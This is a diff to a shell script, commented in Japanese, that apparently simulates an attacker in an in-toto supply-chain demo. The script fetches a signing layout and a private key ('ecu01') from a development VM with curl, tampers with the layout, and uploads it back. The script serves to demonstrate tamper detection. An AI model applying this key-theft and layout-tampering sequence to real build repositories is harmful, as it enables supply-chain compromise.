@@ -14,7 +14,7 @@ read -p ">>    Enterキーを押すと次の処理に進みます。"
 if [ $# -eq 0 ]; then
     # develop VMから正規のroot.layoutを取得
     echo ">>    develop VMからroot.layoutを取得"
-    curl http://develop:8000/download/${DEVELOP_LAYOUT}/root.layout \
+    curl http://develop:8000/download/suppliers_repo/layout_file/root.layout \
          -o ecu01/root.layout
 
     echo ">>    取得したroot.layoutを改ざん(鍵なし)"    
@@ -23,9 +23,9 @@ if [ $# -eq 0 ]; then
 elif [ "$1" = "--key-compromise-layout" ]; then
     # develop VMから正規のroot.layoutと鍵を取得
     echo ">>    develop VMからroot.layoutと鍵を取得"
-    curl http://develop:8000/download/${DEVELOP_LAYOUT}/root.layout \
+    curl http://develop:8000/download/suppliers_repo/layout_file/root.layout \
          -o ecu01/root.layout
-    curl http://develop:8000/download/${LAYOUT_KEY}/ecu01 \
+    curl http://develop:8000/download/in_toto/demo/owner_ecu01/ecu01 \
          -o ecu01/key/ecu01
 
     echo ">>    取得したroot.layoutを改ざん(鍵あり)"
@@ -41,5 +41,5 @@ read -p ">>    Enterキーを押すと次の処理に進みます。"
 
 # develop VMに改ざん済みroot.layoutを格納
 echo ">>    developに改ざんしたroot.layoutを格納"
-curl -F "file=@${ATTACKER_LAYOUT}/root.layout" \
+curl -F "file=@${ATTACKER_LAYOUT}/ecu01/root.layout" \
      -F "path=suppliers_repo/layout_file/"  http://develop:8000/upload
